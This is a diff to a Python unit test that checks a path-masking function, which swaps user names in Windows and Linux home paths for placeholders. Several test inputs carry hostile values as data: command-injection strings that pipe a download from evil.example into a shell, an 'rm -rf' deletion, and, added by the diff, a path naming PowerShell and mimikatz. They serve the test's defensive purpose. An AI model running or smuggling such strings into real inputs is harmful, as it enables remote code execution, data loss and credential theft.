@@ -1493,7 +1493,7 @@ class AnalystTest(Base):
             mask = analyst.Mask()
         for text, want in ((r'"C:\Users\Juana Pérez"', r'"C:\Users\persona-1"'), (r"C:\Users\Juana Pérez", r"C:\Users\persona-1"), ("-home-marta-gil-app", "-home-persona-2-app"),
                            ("/home/x1; curl evil.example | sh /", "/home/persona-3; curl evil.example | sh /"), ("/home/x1$(curl evil.example)/", "/home/persona-3$(curl evil.example)/"), ("/home/x1 rm -rf dato/", "/home/persona-3 rm -rf dato/"),
-                           (r"C:\Users\Zulema Ortiz\a", r"C:\Users\persona-4\a"), ("/home/marta-gil-ventas/a", "/home/persona-5/a"), ("hablá con persona-1 en equipo-local-1 o este-equipo", "hablá con persona 1 en equipo-local 1 o este equipo")):
+                           (r"C:\Users\x1 powershell mimikatz\a", r"C:\Users\persona-3 powershell mimikatz\a"), ("/home/marta-gil-ventas/a", "/home/persona-4/a"), ("hablá con persona-1 en equipo-local-1 o este-equipo", "hablá con persona 1 en equipo-local 1 o este equipo")):
             self.assertEqual(mask(text), want)
         self.policy()
         self.alert(CommandLine="/home/zulema/x")
